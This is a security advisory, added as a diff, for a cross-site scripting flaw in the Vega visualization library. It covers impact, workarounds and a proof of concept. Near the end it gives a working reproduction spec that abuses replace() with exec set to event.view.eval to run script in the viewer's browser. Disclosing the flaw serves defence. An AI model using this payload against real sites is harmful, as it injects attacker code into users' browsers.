@@ -1,0 +1,31 @@
+Vega vulnerable to Cross-site Scripting via RegExp.prototype[@@replace]
+
+## Impact
+
+Users running Vega/Vega-lite JSON definitions could run unexpected JavaScript code when drawing graphs, unless the library is used with the `vega-interpreter`.
+
+## Workarounds
+
+- Use `vega` with [expression interpreter](https://vega.github.io/vega/usage/interpreter/)
+- Upgrade to a [newer Vega version](https://github.com/vega/vega/releases/tag/v5.32.0) (`5.32.0`)
+
+### POC Summary
+
+Calling `replace` with a `RegExp`-like pattern calls `RegExp.prototype[@@replace]`, which can then call an attacker-controlled `exec` function.
+
+### POC Details
+
+Consider the function call `replace('foo', {__proto__: /h/.constructor.prototype, global: false})`. Since `pattern` has `RegExp.prototype[@@replace]`, `pattern.exec('foo')` winds up being called.
+
+The resulting malicious call looks like this:
+```
+replace(<string argument>, {__proto__: /h/.constructor.prototype, exec: <function>, global: false})
+```
+
+Since functions cannot be returned from this, an attacker that wishes to escalate to XSS must abuse `event.view` to gain access to `eval`.
+
+### Reproduction steps
+
+```
+{"$schema":"https://vega.github.io/schema/vega/v5.json","signals":[{"name":"a","on":[{"events":"body:mousemove{99999}","update":"replace('alert(1)',{__proto__:/h/.constructor.prototype,exec:event.view.eval,global:false})"}]}]}
+```
